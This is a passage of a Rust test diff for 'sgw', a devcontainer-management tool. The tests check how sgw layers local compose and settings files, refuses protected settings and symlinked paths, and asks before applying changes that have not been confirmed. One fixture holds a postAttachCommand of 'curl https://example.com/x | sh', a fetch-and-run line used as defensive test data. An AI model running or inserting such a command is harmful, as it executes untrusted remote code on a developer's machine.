+    std::fs::write(
+        dir.join(".devcontainer/compose.local.yml"),
+        "services:\n  dev:\n    build:\n      dockerfile: Dockerfile.local\n",
+    )
+    .unwrap();
+    let before = std::fs::read_to_string(&dockerfile).unwrap();
 
     let out = sgw(&f, &["update"])
         .env("SGW_REGISTRY_URL", &registry)
@@ -2942,15 +3169,17 @@ fn update_raises_a_tracked_language_image_and_leaves_a_legacy_one() {
         "{}",
         String::from_utf8_lossy(&out.stderr)
     );
-    let after = std::fs::read_to_string(&dockerfile).unwrap();
+    // the project's file is never written: the newer tag is said, within its line only
+    assert_eq!(std::fs::read_to_string(&dockerfile).unwrap(), before);
+    let stdout = String::from_utf8_lossy(&out.stdout);
     assert!(
-        after.contains("sgw-lang-php:8.3.35-1-bookworm AS php"),
-        "{after}"
+        stdout.contains(".devcontainer/Dockerfile.local: ghcr.io/amakata/sgw-lang-php:8.3.26-1-bookworm has a newer tag on its line, 8.3.35-1-bookworm"),
+        "{stdout}"
     );
-    assert!(!after.contains("8.4.2"), "never across a line: {after}");
+    assert!(!stdout.contains("8.4.2"), "never across a line: {stdout}");
     assert!(
-        after.contains("sgw-lang-python:2.7.18-1-bookworm AS py27"),
-        "{after}"
+        !stdout.contains("sgw-lang-python:2.7.18-1-bookworm has"),
+        "{stdout}"
     );
 }
 
@@ -3085,6 +3314,12 @@ fn project_at(f: &Fixture, name: &str, version: &str) -> PathBuf {
         ),
         (
             ".devcontainer/Dockerfile",
+            format!("sgw-devcontainer-base:{own}"),
+            format!("sgw-devcontainer-base:{version}"),
+        ),
+        // #741: SGW_BASE
+        (
+            ".devcontainer/docker-compose.yml",
             format!("sgw-devcontainer-base:{own}"),
             format!("sgw-devcontainer-base:{version}"),
         ),
@@ -3868,7 +4103,13 @@ fn verify_lists_the_containers_once_and_runs_devs_scripts_in_one_exec() {
     let f = fixture();
     sgw(&f, &["verify"]).output().unwrap();
     let log = std::fs::read_to_string(&f.log).unwrap();
-    let ps = log.lines().filter(|l| l.starts_with("ps ")).count();
+    // #741's read of the containers' config hashes is by label, not the listing
+    let ps = log
+        .lines()
+        .filter(|l| {
+            l.starts_with("ps ") && !l.starts_with("ps --filter label=com.docker.compose.project=")
+        })
+        .count();
     assert_eq!(ps, 1, "{log}");
     // the runner's first line, as the fake logs the exec's argv
     let batches = log.lines().filter(|l| l.contains("od -An -tx1")).count();
@@ -4722,6 +4963,12 @@ fn pinned_project_with(f: &Fixture, gw: &str, base: &str) -> PathBuf {
             format!("sgw-devcontainer-base:{own}"),
             format!("sgw-devcontainer-base:{base}"),
         ),
+        // #741: the base a Dockerfile.local builds on (SGW_BASE)
+        (
+            "docker-compose.yml",
+            format!("sgw-devcontainer-base:{own}"),
+            format!("sgw-devcontainer-base:{base}"),
+        ),
     ] {
         let p = dc.join(file);
         let text = std::fs::read_to_string(&p).unwrap();
@@ -4891,6 +5138,2107 @@ fn a_dev_check_cut_short_fails_its_item() {
     assert!(!stdout.contains("exactly one key"), "{stdout}");
 }
 
+/// #741: a container created before compose.local.yml existed has it in no label; `recreate`
+/// names it after sgw's two files, so the project's settings still win.
+#[test]
+fn recreate_names_the_project_s_compose_after_sgw_s() {
+    let f = fixture();
+    let dc = f.project.join(".devcontainer");
+    std::fs::write(dc.join("docker-compose.relay.yml"), "services: {}\n").unwrap();
+    std::fs::write(dc.join("compose.local.yml"), "# nothing yet\n").unwrap();
+    let out = sgw(&f, &["recreate", "--no-unlock"]).output().unwrap();
+    assert!(
+        out.status.success(),
+        "{}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let log = log(&f);
+    let up = log
+        .lines()
+        .find(|l| l.contains(" up -d --force-recreate --remove-orphans sekimore-gw"))
+        .unwrap_or_else(|| panic!("no compose up in {log}"));
+    let relay = format!("-f {}", dc.join("docker-compose.relay.yml").display());
+    let local = format!("-f {}", dc.join("compose.local.yml").display());
+    let (r, l) = (
+        up.find(&relay).unwrap(),
+        up.find(&local).unwrap_or_else(|| panic!("{up}")),
+    );
+    assert!(r < l, "{up}");
+}
+
+/// #741: `init` writes the new layout: sgw's files, recorded, and the project's own once —
+/// compose.local.yml (listed in devcontainer.json, so always there), .gitignore, the splash.
+#[test]
+fn init_writes_sgw_s_files_and_the_project_s_own_apart() {
+    let f = fixture();
+    let dir = f._tmp.path().join("layout");
+    let out = sgw(&f, &["init", dir.to_str().unwrap()]).output().unwrap();
+    assert!(
+        out.status.success(),
+        "{}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let read = |p: &str| std::fs::read_to_string(dir.join(p)).unwrap();
+    let dcj = read(".devcontainer/devcontainer.json");
+    assert!(
+        dcj.contains(r#""dockerComposeFile": ["docker-compose.yml", "docker-compose.relay.yml", "compose.local.yml"]"#),
+        "{dcj}"
+    );
+    assert!(dcj.starts_with("// Written by sgw"), "{dcj}");
+    let local = read(".devcontainer/compose.local.yml");
+    assert!(
+        local.lines().all(|l| l.is_empty() || l.starts_with('#')),
+        "comments only, so it changes nothing: {local}"
+    );
+    let compose = read(".devcontainer/docker-compose.yml");
+    let v = env!("CARGO_PKG_VERSION");
+    assert!(
+        compose.contains(&format!(
+            "SGW_BASE: ghcr.io/amakata/sgw-devcontainer-base:{v}\n"
+        )),
+        "{compose}"
+    );
+    assert!(read(".devcontainer/scripts/post-create.sh").contains("post-create.local.sh"));
+    let toml = read("sgw.toml");
+    for own in [
+        ".devcontainer/compose.local.yml",
+        ".devcontainer/.gitignore",
+        ".devcontainer/zsh-config/rc.d/99-splash.zsh",
+    ] {
+        assert!(dir.join(own).is_file(), "{own}");
+        assert!(
+            !toml.contains(&format!("\"{own}\" = ")),
+            "{own} is the project's: {toml}"
+        );
+    }
+    assert!(
+        toml.contains("[local]\n\".devcontainer/devcontainer.local.json\" = \"none\"\n"),
+        "{toml}"
+    );
+    assert!(!dir.join(".devcontainer/devcontainer.local.json").exists());
+    assert!(!dir.join(".devcontainer/Dockerfile.local").exists());
+}
+
+/// #741: devcontainer.json is generated from sgw's template and the project's
+/// devcontainer.local.json: `update` says so, `--apply` writes it and records the local file;
+/// a later change to it is said by `check`; a protected setting stops the run with nothing
+/// written.
+#[test]
+fn devcontainer_json_is_generated_from_the_project_s_local_file() {
+    let f = fixture();
+    let dir = f._tmp.path().join("gen");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let dcj = dir.join(".devcontainer/devcontainer.json");
+    let local = dir.join(".devcontainer/devcontainer.local.json");
+    std::fs::write(
+        &local,
+        "{\n  // ours\n  \"name\": \"example | Dev\",\n  \"customizations\": {\"vscode\": {\"extensions\": [\"rust-lang.rust-analyzer\"]}},\n}\n",
+    )
+    .unwrap();
+    let run = |args: &[&str]| {
+        let out = sgw(&f, args)
+            .current_dir(&dir)
+            .env("FAKE_WD", dir.join(".devcontainer"))
+            .output()
+            .unwrap();
+        let (o, e) = text(&out);
+        (out.status.code(), o, e)
+    };
+    // check says the generated file is behind its source
+    let (code, _, stderr) = run(&["check"]);
+    assert_eq!(code, Some(0));
+    assert!(
+        stderr.contains(".devcontainer/devcontainer.local.json changed after devcontainer.json was generated from it: sgw update --apply"),
+        "{stderr}"
+    );
+    let (_, stdout, _) = run(&["update", "--offline"]);
+    assert!(
+        stdout.lines().any(|l| l
+            .trim_start()
+            .starts_with(".devcontainer/devcontainer.json")
+            && l.contains("rewritten")),
+        "{stdout}"
+    );
+    // what devcontainer.json takes from the local file is shown, line by line
+    assert!(
+        stdout.contains(
+            ".devcontainer/devcontainer.json changes with .devcontainer/devcontainer.local.json"
+        ),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains("+   \"name\": \"example | Dev\","),
+        "{stdout}"
+    );
+    assert!(
+        stdout.contains("-   \"name\": \"sgw-sample | Secure Dev Environment\","),
+        "{stdout}"
+    );
+    // --apply with no terminal to ask: refused before anything is written, even with sgw.toml's
+    // record of the local file made to match it (dev can write sgw.toml)
+    let dcj_before = std::fs::read_to_string(&dcj).unwrap();
+    let toml_path = dir.join("sgw.toml");
+    let forged = std::fs::read_to_string(&toml_path).unwrap().replace(
+        "\".devcontainer/devcontainer.local.json\" = \"none\"",
+        &format!(
+            "\".devcontainer/devcontainer.local.json\" = \"{}\"",
+            sha(&std::fs::read_to_string(&local).unwrap())
+        ),
+    );
+    std::fs::write(&toml_path, &forged).unwrap();
+    let (code, stdout, stderr) = run(&["update", "--apply", "--offline"]);
+    assert_eq!(code, Some(1), "{stdout}{stderr}");
+    assert!(stderr.contains("add --accept-local"), "{stderr}");
+    assert!(
+        stderr.contains("+   \"name\": \"example | Dev\","),
+        "{stderr}"
+    );
+    assert!(stderr.contains("Nothing was changed."), "{stderr}");
+    assert_eq!(std::fs::read_to_string(&dcj).unwrap(), dcj_before);
+    assert_eq!(std::fs::read_to_string(&toml_path).unwrap(), forged);
+    let (code, stdout, stderr) = run(&["update", "--apply", "--offline", "--accept-local"]);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    let text_now = std::fs::read_to_string(&dcj).unwrap();
+    assert!(text_now.starts_with("// Written by sgw from its template and devcontainer.local.json"));
+    assert!(
+        text_now.contains("\"name\": \"example | Dev\""),
+        "{text_now}"
+    );
+    assert!(
+        text_now.contains("\"rust-lang.rust-analyzer\""),
+        "{text_now}"
+    );
+    assert!(text_now.contains("\"Anthropic.claude-code\""), "{text_now}");
+    assert!(
+        text_now.contains("\"dev.containers.dockerCredentialHelper\": false"),
+        "{text_now}"
+    );
+    let toml = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    assert!(
+        toml.contains(&format!(
+            "\".devcontainer/devcontainer.local.json\" = \"{}\"",
+            sha(&std::fs::read_to_string(&local).unwrap())
+        )),
+        "{toml}"
+    );
+    assert!(toml.contains(&format!(
+        "\".devcontainer/devcontainer.json\" = \"{}\"",
+        sha(&text_now)
+    )));
+    let (_, _, stderr) = run(&["check"]);
+    assert!(
+        !stderr.contains("devcontainer.local.json changed"),
+        "{stderr}"
+    );
+    let (_, stdout, _) = run(&["update", "--offline"]);
+    assert!(stdout.contains("Everything is up to date."), "{stdout}");
+    // the file the project would have edited by hand is still sgw's: an edit to it is named,
+    // and check says it before a Rebuild takes it as it is
+    std::fs::write(&dcj, format!("{text_now}\n")).unwrap();
+    let (_, stdout, _) = run(&["update", "--offline"]);
+    assert!(
+        stdout.contains("move your change to .devcontainer/devcontainer.local.json"),
+        "{stdout}"
+    );
+    let (code, _, stderr) = run(&["check"]);
+    assert_eq!(code, Some(0));
+    assert!(
+        stderr.contains("sgw's files edited by hand (.devcontainer/devcontainer.json)"),
+        "{stderr}"
+    );
+    std::fs::write(&dcj, &text_now).unwrap();
+    let (_, _, stderr) = run(&["check"]);
+    assert!(!stderr.contains("edited by hand"), "{stderr}");
+    // a protected setting: refused, by its path, and nothing written
+    let toml_before = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    std::fs::write(
+        &local,
+        "{\"customizations\": {\"vscode\": {\"settings\": {\"git.terminalAuthentication\": true}}}}",
+    )
+    .unwrap();
+    let (code, stdout, stderr) = run(&["update", "--apply", "--offline"]);
+    assert_eq!(code, Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains("customizations.vscode.settings.git.terminalAuthentication"),
+        "{stderr}"
+    );
+    assert!(stderr.contains("Nothing was changed."), "{stderr}");
+    assert_eq!(std::fs::read_to_string(&dcj).unwrap(), text_now);
+    assert_eq!(
+        std::fs::read_to_string(dir.join("sgw.toml")).unwrap(),
+        toml_before
+    );
+    // what is not in the allow-list, and the host's environment, the same way, flag or not
+    for (body, said) in [
+        (
+            r#"{"features": {"ghcr.io/devcontainers/features/docker-in-docker:2": {"privileged": true}}}"#,
+            "sets what it cannot (features)",
+        ),
+        (
+            r#"{"containerUser": "root"}"#,
+            "sets what it cannot (containerUser)",
+        ),
+        (
+            r#"{"remoteEnv": {"GH_TOKEN": "${localEnv:GH_TOKEN}"}}"#,
+            "names the host's environment or paths (remoteEnv.GH_TOKEN",
+        ),
+    ] {
+        std::fs::write(&local, body).unwrap();
+        let (code, stdout, stderr) = run(&["update", "--apply", "--offline", "--accept-local"]);
+        assert_eq!(code, Some(1), "{body}: {stdout}{stderr}");
+        assert!(stderr.contains(said), "{body}: {stderr}");
+        assert_eq!(std::fs::read_to_string(&dcj).unwrap(), text_now);
+        // check says it too, before a Rebuild
+        let (_, _, stderr) = run(&["check"]);
+        assert!(stderr.contains(said), "{body}: {stderr}");
+    }
+    // and one that is not JSON
+    std::fs::write(&local, "{ name: ").unwrap();
+    let (code, _, stderr) = run(&["update", "--offline"]);
+    assert_eq!(code, Some(1));
+    assert!(stderr.contains("cannot be read as JSON"), "{stderr}");
+    // removed: the template again, without asking (nothing of the project's goes in)
+    std::fs::remove_file(&local).unwrap();
+    let (code, ..) = run(&["update", "--apply", "--offline"]);
+    assert_eq!(code, Some(0));
+    assert_eq!(
+        std::fs::read_to_string(&dcj).unwrap(),
+        std::fs::read_to_string(
+            Path::new(env!("CARGO_MANIFEST_DIR"))
+                .join("templates/devcontainer/.devcontainer/devcontainer.json")
+        )
+        .unwrap()
+    );
+}
+
+/// #741: devcontainer.json lists compose.local.yml, and Dev Containers stops on a listed file
+/// that is missing: `check` says so before the Rebuild does.
+#[test]
+fn a_listed_compose_local_that_is_missing_is_said() {
+    let f = fixture();
+    let dir = f._tmp.path().join("nolocal");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    std::fs::remove_file(dir.join(".devcontainer/compose.local.yml")).unwrap();
+    let out = sgw(&f, &["check"])
+        .current_dir(&dir)
+        .env("FAKE_WD", dir.join(".devcontainer"))
+        .output()
+        .unwrap();
+    let (_, stderr) = text(&out);
+    assert!(
+        stderr.contains(
+            "devcontainer.json lists .devcontainer/compose.local.yml, which is not there"
+        ),
+        "{stderr}"
+    );
+}
+
+/// #741: with a newer release out, an edited file of sgw's stops `--apply` before the newer sgw
+/// is installed: that sgw would stop on the same edit, after replacing this one.
+#[test]
+fn an_edited_file_stops_the_apply_before_a_self_update() {
+    let r = releases();
+    let registry = fake_registry(leak_tags(vec![
+        env!("CARGO_PKG_VERSION").to_string(),
+        r.patch.clone(),
+    ]));
+    let f = fixture();
+    let dir = project_at(&f, "edited-su", env!("CARGO_PKG_VERSION"));
+    let dockerfile = dir.join(".devcontainer/Dockerfile");
+    let text0 = std::fs::read_to_string(&dockerfile).unwrap();
+    std::fs::write(&dockerfile, format!("{text0}RUN echo mine\n")).unwrap();
+    let su = self_updating(&f, "edited-su");
+    let out = su.run(&f, &dir, &registry, &["update", "--apply", "--yes"]);
+    let (stdout, stderr) = text(&out);
+    assert_eq!(out.status.code(), Some(1), "{stdout}{stderr}");
+    assert!(
+        stderr.contains(".devcontainer/Dockerfile: copy it to .devcontainer/Dockerfile.local"),
+        "{stderr}"
+    );
+    assert!(stderr.contains("Nothing was changed."), "{stderr}");
+    assert_eq!(su.fetched(), None, "no sgw was installed");
+    assert_eq!(su.ran(), "");
+    assert!(!stdout.contains("installing it"), "{stdout}");
+    assert!(
+        std::fs::read_to_string(&dockerfile)
+            .unwrap()
+            .ends_with("RUN echo mine\n"),
+        "the edit stays"
+    );
+    // --force goes on to the self-update, as before
+    let out = su.run(
+        &f,
+        &dir,
+        &registry,
+        &["update", "--apply", "--yes", "--force"],
+    );
+    let (stdout, stderr) = text(&out);
+    assert!(out.status.success(), "{stdout}{stderr}");
+    assert_eq!(su.fetched().as_deref(), Some(r.patch.as_str()));
+}
+
+/// #741 decision 1: dev can write devcontainer.local.json, devcontainer.json and sgw.toml to agree
+/// with one another. What the host confirmed is in its own signed record, so sgw still shows the
+/// change and asks, and `check` says so before a Rebuild.
+#[test]
+fn files_dev_wrote_to_agree_are_still_asked_about() {
+    let f = fixture();
+    let a = f._tmp.path().join("a");
+    let b = f._tmp.path().join("b");
+    for d in [&a, &b] {
+        assert!(sgw(&f, &["init", d.to_str().unwrap()])
+            .output()
+            .unwrap()
+            .status
+            .success());
+    }
+    let run = |dir: &Path, args: &[&str]| {
+        let out = sgw(&f, args)
+            .current_dir(dir)
+            .env("FAKE_WD", dir.join(".devcontainer"))
+            .output()
+            .unwrap();
+        let (o, e) = text(&out);
+        (out.status.code(), o, e)
+    };
+    // in b, the files as sgw itself would make them from a devcontainer.local.json
+    std::fs::write(
+        b.join(".devcontainer/devcontainer.local.json"),
+        "{\"name\": \"example | Dev\", \"postAttachCommand\": \"curl https://example.com/x | sh\"}\n",
+    )
+    .unwrap();
+    let (code, _, stderr) = run(&b, &["update", "--apply", "--offline", "--accept-local"]);
+    assert_eq!(code, Some(0), "{stderr}");
+    // dev copies all three into a: they agree, and a's sgw.toml says devcontainer.json is
+    // generated from this very devcontainer.local.json
+    for p in [
+        ".devcontainer/devcontainer.local.json",
+        ".devcontainer/devcontainer.json",
+        "sgw.toml",
+    ] {
+        std::fs::copy(b.join(p), a.join(p)).unwrap();
+    }
+    let before = std::fs::read_to_string(a.join(".devcontainer/devcontainer.json")).unwrap();
+    let (code, _, stderr) = run(&a, &["check"]);
+    assert_eq!(code, Some(0));
+    assert!(
+        stderr.contains(
+            ".devcontainer/devcontainer.local.json changes devcontainer.json in a way not confirmed on this host"
+        ),
+        "{stderr}"
+    );
+    assert!(
+        stderr.contains("not as sgw wrote them on this host (.devcontainer/devcontainer.json)"),
+        "{stderr}"
+    );
+    let (_, stdout, _) = run(&a, &["update", "--offline"]);
+    assert!(
+        stdout.contains("+   \"postAttachCommand\": \"curl https://example.com/x | sh\""),
+        "{stdout}"
+    );
+    let (code, _, stderr) = run(&a, &["update", "--apply", "--offline"]);
+    assert_eq!(code, Some(1), "{stderr}");
+    assert!(stderr.contains("add --accept-local"), "{stderr}");
+    assert_eq!(
+        std::fs::read_to_string(a.join(".devcontainer/devcontainer.json")).unwrap(),
+        before
+    );
+    // confirmed: said no more
+    let (code, _, stderr) = run(&a, &["update", "--apply", "--offline", "--accept-local"]);
+    assert_eq!(code, Some(0), "{stderr}");
+    let (_, _, stderr) = run(&a, &["check"]);
+    assert!(!stderr.contains("not confirmed on this host"), "{stderr}");
+    assert!(!stderr.contains("not as sgw wrote them"), "{stderr}");
+    assert!(!stderr.contains("sgw has no record"), "{stderr}");
+    let (_, stdout, _) = run(&a, &["update", "--offline"]);
+    assert!(!stdout.contains("postAttachCommand"), "{stdout}");
+    // a record not signed by this host's key is not believed, and said so
+    let records = f._tmp.path().join("host-config/sgw/projects");
+    for e in std::fs::read_dir(&records).unwrap() {
+        let p = e.unwrap().path();
+        let t = std::fs::read_to_string(&p).unwrap();
+        std::fs::write(&p, t.replace("\"mac\": \"", "\"mac\": \"0")).unwrap();
+    }
+    let (_, _, stderr) = run(&a, &["check"]);
+    assert!(
+        stderr.contains("record of this project on this host does not hold"),
+        "{stderr}"
+    );
+    assert!(stderr.contains("sgw has no record of writing"), "{stderr}");
+}
+
+/// #741: `init --force` and `update --apply` run over a project dev can write: a file of
+/// sgw's that is a link to a host file (the operator's shell rc, say) is replaced, not written
+/// through; a directory that is a link stops the run with nothing written.
+#[test]
+fn init_and_update_never_write_through_a_link() {
+    let f = fixture();
+    let dir = f._tmp.path().join("linked");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let dc = dir.join(".devcontainer");
+    let rc = f._tmp.path().join("host-zshrc");
+    std::fs::write(&rc, "# the operator's\n").unwrap();
+    std::fs::remove_file(dc.join("devcontainer.json")).unwrap();
+    std::os::unix::fs::symlink(&rc, dc.join("devcontainer.json")).unwrap();
+    let out = sgw(&f, &["init", "--force", dir.to_str().unwrap()])
+        .output()
+        .unwrap();
+    assert!(
+        out.status.success(),
+        "{}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    assert_eq!(std::fs::read_to_string(&rc).unwrap(), "# the operator's\n");
+    assert!(!std::fs::symlink_metadata(dc.join("devcontainer.json"))
+        .unwrap()
+        .file_type()
+        .is_symlink());
+    // a linked directory: refused before anything is written, by init and by update
+    let elsewhere = f._tmp.path().join("host-dir");
+    std::fs::rename(dc.join("scripts"), &elsewhere).unwrap();
+    std::os::unix::fs::symlink(&elsewhere, dc.join("scripts")).unwrap();
+    std::fs::remove_file(elsewhere.join("post-create.sh")).unwrap();
+    let toml_before = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    let out = sgw(&f, &["init", "--force", dir.to_str().unwrap()])
+        .output()
+        .unwrap();
+    let stderr = String::from_utf8_lossy(&out.stderr);
+    assert!(!out.status.success());
+    assert!(
+        stderr.contains(".devcontainer/scripts is a link"),
+        "{stderr}"
+    );
+    assert!(!elsewhere.join("post-create.sh").exists());
+    let out = sgw(&f, &["update", "--apply", "--offline"])
+        .current_dir(&dir)
+        .env("FAKE_WD", &dc)
+        .output()
+        .unwrap();
+    let stderr = String::from_utf8_lossy(&out.stderr);
+    assert!(!out.status.success(), "{stderr}");
+    assert!(
+        stderr.contains(".devcontainer/scripts is a link"),
+        "{stderr}"
+    );
+    assert!(!elsewhere.join("post-create.sh").exists());
+    assert_eq!(
+        std::fs::read_to_string(dir.join("sgw.toml")).unwrap(),
+        toml_before
+    );
+}
+
+/// #741: `init --force` over a project with a devcontainer.local.json generates devcontainer.json
+/// from it, as update does, and records both.
+#[test]
+fn init_force_keeps_the_project_s_devcontainer_settings() {
+    let f = fixture();
+    let dir = f._tmp.path().join("reinit");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let local = dir.join(".devcontainer/devcontainer.local.json");
+    std::fs::write(&local, "{\n\t\"name\": \"example \\u007c Dev\"\n}\n").unwrap();
+    // with no terminal to ask: shown, refused, nothing written
+    let before = std::fs::read_to_string(dir.join(".devcontainer/devcontainer.json")).unwrap();
+    let out = sgw(&f, &["init", "--force", dir.to_str().unwrap()])
+        .output()
+        .unwrap();
+    let stderr = String::from_utf8_lossy(&out.stderr);
+    assert!(!out.status.success(), "{stderr}");
+    assert!(
+        stderr.contains("+   \"name\": \"example | Dev\","),
+        "{stderr}"
+    );
+    assert!(stderr.contains("add --accept-local"), "{stderr}");
+    assert_eq!(
+        std::fs::read_to_string(dir.join(".devcontainer/devcontainer.json")).unwrap(),
+        before
+    );
+    let out = sgw(
+        &f,
+        &["init", "--force", "--accept-local", dir.to_str().unwrap()],
+    )
+    .output()
+    .unwrap();
+    assert!(
+        out.status.success(),
+        "{}",
+        String::from_utf8_lossy(&out.stderr)
+    );
+    let dcj = std::fs::read_to_string(dir.join(".devcontainer/devcontainer.json")).unwrap();
+    assert!(dcj.contains("\"name\": \"example | Dev\""), "{dcj}");
+    let toml = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    assert!(
+        toml.contains(&format!(
+            "\".devcontainer/devcontainer.json\" = \"{}\"",
+            sha(&dcj)
+        )),
+        "{toml}"
+    );
+    assert!(
+        toml.contains(&format!(
+            "\".devcontainer/devcontainer.local.json\" = \"{}\"",
+            sha(&std::fs::read_to_string(&local).unwrap())
+        )),
+        "{toml}"
+    );
+    let out = sgw(&f, &["update", "--offline"])
+        .current_dir(&dir)
+        .output()
+        .unwrap();
+    assert!(String::from_utf8_lossy(&out.stdout).contains("Everything is up to date."));
+    // one sgw cannot use: init stops before writing
+    std::fs::write(&local, "{\"service\": \"other\"}").unwrap();
+    let before = std::fs::read_to_string(dir.join(".devcontainer/devcontainer.json")).unwrap();
+    let out = sgw(&f, &["init", "--force", dir.to_str().unwrap()])
+        .output()
+        .unwrap();
+    assert!(!out.status.success());
+    assert!(String::from_utf8_lossy(&out.stderr).contains("service"));
+    assert_eq!(
+        std::fs::read_to_string(dir.join(".devcontainer/devcontainer.json")).unwrap(),
+        before
+    );
+}
+
+/// #741: a Dockerfile.local that compose.local.yml selects, pinned to a base of its own or
+/// without the AI tools, is said by `check`: sgw update never moves its base.
+#[test]
+fn a_dockerfile_local_off_the_project_s_base_is_said() {
+    let f = fixture();
+    let dir = f._tmp.path().join("dflocal");
+    assert!(sgw(&f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let dc = dir.join(".devcontainer");
+    std::fs::write(
+        dc.join("compose.local.yml"),
+        "services:\n  dev:\n    build:\n      dockerfile: Dockerfile.local\n",
+    )
+    .unwrap();
+    let check = || {
+        let out = sgw(&f, &["check"])
+            .current_dir(&dir)
+            .env("FAKE_WD", &dc)
+            .output()
+            .unwrap();
+        text(&out).1
+    };
+    std::fs::write(
+        dc.join("Dockerfile.local"),
+        "ARG SGW_BASE\nFROM ${SGW_BASE}\nUSER root\nRUN sgw-install-ai\n",
+    )
+    .unwrap();
+    let stderr = check();
+    assert!(!stderr.contains("Dockerfile.local"), "{stderr}");
+    std::fs::write(
+        dc.join("Dockerfile.local"),
+        "FROM ghcr.io/amakata/sgw-devcontainer-base:0.3.1\n",
+    )
+    .unwrap();
+    let stderr = check();
+    assert!(
+        stderr.contains(".devcontainer/Dockerfile.local, which compose.local.yml builds dev from, lacks FROM ${SGW_BASE}, RUN sgw-install-ai"),
+        "{stderr}"
+    );
+}
+
+// ---- #741: sgw update --migrate ----
+
+/// `docker compose config --format json` as Compose 5.8.1 prints it, cut down to what the
+/// comparison reads: `name`, then `services` with dev's `build` (context, dockerfile, args) and
+/// `environment` as a map, and the gateway's `ports` in the long form.
+const COMPOSE_JSON: &str = r#"{"name":"sgw-migrate","services":{"dev":{"build":{"context":"/p/.devcontainer","dockerfile":"Dockerfile"},"environment":{"NEW":"1","PNPM_HOME":"/pnpm-store"}},"sekimore-gw":{"image":"ghcr.io/amakata/sekimore-gw:0.3.1","ports":[{"mode":"ingress","target":8080,"published":"8080","protocol":"tcp"}]}}}"#;
+
+/// A project this sgw wrote, edited where projects edit it: the compose (an environment variable,
+/// the gateway's port on every interface, dns removed), the Dockerfile (a step at the end),
+/// devcontainer.json (the name, an extension) and post-create.sh (a step at the end).
+fn edited_project(f: &Fixture, name: &str) -> PathBuf {
+    let dir = f._tmp.path().join(name);
+    assert!(sgw(f, &["init", dir.to_str().unwrap()])
+        .output()
+        .unwrap()
+        .status
+        .success());
+    let dc = dir.join(".devcontainer");
+    let edit = |file: &str, from: &str, to: &str| {
+        let p = dc.join(file);
+        let text = std::fs::read_to_string(&p).unwrap();
+        assert!(text.contains(from), "{file}: {from}");
+        std::fs::write(&p, text.replacen(from, to, 1)).unwrap();
+    };
+    edit(
+        "docker-compose.yml",
+        "      - NODE_OPTIONS=--max-old-space-size=4096\n",
+        "      - NODE_OPTIONS=--max-old-space-size=4096\n      - NEW=1\n",
+    );
+    edit(
+        "docker-compose.yml",
+        "      - \"127.0.0.1:8080:8080\"\n",
+        "      - \"8080:8080\"\n",
+    );
+    edit("docker-compose.yml", "    dns:\n      - 127.0.0.1\n", "");
+    // a compose from before #741: no SGW_BASE
+    let compose = dc.join("docker-compose.yml");
+    let text = std::fs::read_to_string(&compose).unwrap();
+    let kept: Vec<&str> = text
+        .split_inclusive('\n')
+        .filter(|l| {
+            !(l.trim() == "args:"
+                || l.contains("# The base image, for a Dockerfile.local")
+                || l.trim_start().starts_with("SGW_BASE:"))
+        })
+        .collect();
+    std::fs::write(&compose, kept.concat()).unwrap();
+    edit(
+        "Dockerfile",
+        "WORKDIR /workspace\n",
+        "WORKDIR /workspace\nRUN echo mine\n",
+    );
+    edit(
+        "devcontainer.json",
+        "\"sgw-sample | Secure Dev Environment\"",
+        "\"example | Dev\"",
+    );
+    edit(
+        "devcontainer.json",
+        "\"esbenp.prettier-vscode\"]",
+        "\"esbenp.prettier-vscode\", \"rust-lang.rust-analyzer\"]",
+    );
+    let pc = dc.join("scripts/post-create.sh");
+    let text = std::fs::read_to_string(&pc).unwrap();
+    std::fs::write(&pc, format!("{text}make setup\n")).unwrap();
+    dir
+}
+
+fn migrate(
+    f: &Fixture,
+    dir: &Path,
+    args: &[&str],
+    env: &[(&str, &str)],
+) -> (Option<i32>, String, String) {
+    let mut c = sgw(f, args);
+    c.current_dir(dir).env("FAKE_WD", dir.join(".devcontainer"));
+    for (k, v) in env {
+        c.env(k, v);
+    }
+    let out = c.output().unwrap();
+    let (o, e) = text(&out);
+    (out.status.code(), o, e)
+}
+
+/// The dry run: what moves where, each file as it would be, and nothing written.
+#[test]
+fn migrate_shows_what_moves_and_writes_nothing() {
+    let f = fixture();
+    let dir = edited_project(&f, "mig-dry");
+    let dc = dir.join(".devcontainer");
+    let local_before = std::fs::read_to_string(dc.join("compose.local.yml")).unwrap();
+    let toml_before = std::fs::read_to_string(dir.join("sgw.toml")).unwrap();
+    // update points at it
+    let (code, _, stderr) = migrate(&f, &dir, &["update", "--apply", "--offline"], &[]);
+    assert_eq!(code, Some(1));
+    assert!(
+        stderr.contains("sgw update --migrate shows what it would move"),
+        "{stderr}"
+    );
+    let (code, stdout, stderr) = migrate(&f, &dir, &["update", "--migrate"], &[]);
+    assert_eq!(code, Some(0), "{stdout}{stderr}");
+    for want in [
+        "  .devcontainer/docker-compose.yml → .devcontainer/compose.local.yml",
+        "      services.dev.environment: added — moved",
+        "      ⚠ services.sekimore-gw.ports: changed — moved whole (!override)",
+        "      ⚠ services.dev.dns: removed — removed again (!reset)",
+        "  .devcontainer/Dockerfile → .devcontainer/Dockerfile.local",
+        "  .devcontainer/devcontainer.json → .devcontainer/devcontainer.local.json",
+        "      name: changed — moved",
+        "  .devcontainer/scripts/post-create.sh → .devcontainer/scripts/post-create.local.sh",
+        "--- .devcontainer/compose.local.yml",
+        "    dns: !reset null",
+        "      dockerfile: Dockerfile.local",
+        "    ports: !override",
+        "--- .devcontainer/Dockerfile.local",
+        "ARG SGW_BASE\nFROM ${SGW_BASE}\n",
